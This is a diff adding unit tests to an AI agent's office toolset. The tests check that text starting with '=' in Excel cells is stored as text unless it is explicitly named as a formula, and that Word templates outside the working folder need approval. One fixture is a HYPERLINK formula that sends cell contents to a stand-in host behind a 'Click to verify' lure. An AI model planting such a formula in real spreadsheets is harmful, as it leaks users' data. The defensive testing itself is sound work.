@@ -9,7 +9,7 @@ import zipfile
 from openpyxl import Workbook
 
 from _harness import RecordingApproval, sandbox
-from eustace import core, toolset
+from eustace import core, toolset, security
 
 MACRO_MAIN = b"application/vnd.ms-excel.sheet.macroEnabled.main+xml"
 PLAIN_MAIN = b"application/vnd.openxmlformats-officedocument.spreadsheetml.sheet.main+xml"
@@ -31,6 +31,84 @@ def make_xlsm(path: str) -> None:
                 )
             dst.writestr(name, data)
         dst.writestr("xl/vbaProject.bin", b"FAKE-VBA-PROJECT")
+
+
+class ExcelTextStaysTextTests(unittest.TestCase):
+    """What the model writes into a cell is text unless the call names the cell as a formula."""
+    LINK = '=HYPERLINK("http://x.example/?"&A1,"Click to verify")'
+
+    def kinds(self, path, *refs):
+        import openpyxl
+        sheet = openpyxl.load_workbook(path).active
+        return [(sheet[ref].value, sheet[ref].data_type) for ref in refs]
+
+    def test_text_that_starts_with_an_equals_sign_is_not_a_formula_anywhere_it_can_be_written(self):
+        approval = RecordingApproval(default=True)
+        with sandbox(approval=approval) as (ws, _):
+            said = toolset.office.update_excel("book.xlsx", append_rows=[["Vendor", self.LINK], ["+plus", "@at"]],
+                                               cell_updates={"d1": self.LINK, "D2": "=1+1", "D3": 7})
+            self.assertIn("Success", said)
+            self.assertIn("3 values starting with '=' were stored as text", said)
+            self.assertEqual(self.kinds("book.xlsx", "A1", "B1", "A2", "B2", "D1", "D2", "D3"),
+                             [("Vendor", "s"), (self.LINK, "s"), ("+plus", "s"), ("@at", "s"), (self.LINK, "s"), ("=1+1", "s"), (7, "n")])
+            self.assertNotIn("Formulas", approval.calls[0][1])
+            chart = {"type": "bar", "title": "=cmd", "labels": ["=A1", "b"], "values": [1, 2]}
+            self.assertIn("Success", toolset.office.update_excel("chart.xlsx", chart=chart))
+            import openpyxl
+            cells = [c for row in openpyxl.load_workbook("chart.xlsx").active.iter_rows() for c in row if c.value is not None]
+            self.assertTrue(cells)
+            self.assertEqual([c.value for c in cells if c.data_type == "f"], [])
+
+    def test_a_formula_is_one_only_where_the_call_names_the_cell_and_the_approval_leads_with_it(self):
+        approval = RecordingApproval(default=True)
+        with sandbox(approval=approval) as (ws, _):
+            updates = {f"A{n}": f"note {n}" for n in range(1, 31)} | {"C31": "=SUM(B1:B30)", "C32": "=not this one"}
+            said = toolset.office.update_excel("book.xlsx", cell_updates=updates, formulas=["c31"])
+            self.assertIn("1 value starting with '=' was stored as text", said)
+            self.assertEqual(self.kinds("book.xlsx", "C31", "C32"), [("=SUM(B1:B30)", "f"), ("=not this one", "s")])
+            shown = approval.calls[0][1]
+            self.assertLess(shown.index("Formulas, which Excel works out"), shown.index("Cell updates (31)"))
+            self.assertIn("C31 := =SUM(B1:B30)", shown)
+            self.assertIn("(+6 more cells)", shown)
+
+    def test_a_formula_named_for_a_cell_that_has_none_changes_nothing(self):
+        approval = RecordingApproval(default=True)
+        with sandbox(approval=approval) as (ws, _):
+            for updates, named in (({"A1": "text"}, ["A1"]), ({"A1": "=1"}, ["B1"]), ({"A1": 5}, ["A1"]), ({}, ["A1"])):
+                self.assertIn("No changes were made", toolset.office.update_excel("book.xlsx", cell_updates=updates, formulas=named))
+            self.assertEqual((approval.calls, os.listdir(ws)), ([], []))
+
+    def test_many_formulas_are_counted_in_the_approval(self):
+        approval = RecordingApproval(default=True)
+        with sandbox(approval=approval):
+            updates = {f"A{n}": f"=B{n}*2" for n in range(1, 41)}
+            toolset.office.update_excel("book.xlsx", cell_updates=updates, formulas=list(updates))
+            self.assertIn("(40):", approval.calls[0][1])
+            self.assertIn("(+15 more formulas)", approval.calls[0][1])
+            self.assertNotIn("Cell updates", approval.calls[0][1])
+
+
+class TemplateOutsideTests(unittest.TestCase):
+    def test_a_word_template_in_another_folder_is_asked_about_like_any_read_there(self):
+        import docx
+        approval = RecordingApproval(False)
+        with sandbox(approval=approval) as (ws, _):
+            outside = os.path.join(os.path.dirname(ws), "templates")
+            os.makedirs(outside)
+            for folder in (outside, ws):
+                doc = docx.Document()
+                doc.add_paragraph("Dear [NAME]")
+                doc.save(os.path.join(folder, "memo.docx"))
+            said = toolset.office.fill_docx_template(os.path.join(outside, "memo.docx"), "out.docx", {"[NAME]": "Pat"})
+            self.assertIn("did NOT approve using a template outside", said)
+            self.assertEqual([c[0] for c in approval.calls], ["Use Word template outside the working directory"])
+            self.assertFalse(os.path.exists("out.docx"))
+            approval.default = True
+            self.assertIn("Success", toolset.office.fill_docx_template(os.path.join(outside, "memo.docx"), "out.docx", {"[NAME]": "Pat"}))
+            self.assertTrue(security.permissions._OUTSIDE_TEXT["outside"])       # and what it brought counts as outside text
+            self.assertEqual(len(approval.calls), 3)                             # the read, then the write
+            self.assertIn("Success", toolset.office.fill_docx_template("memo.docx", "in.docx", {"[NAME]": "Pat"}))
+            self.assertEqual(len(approval.calls), 4)                             # a template in the folder: the write alone
 
 
 class ExcelMacroTests(unittest.TestCase):
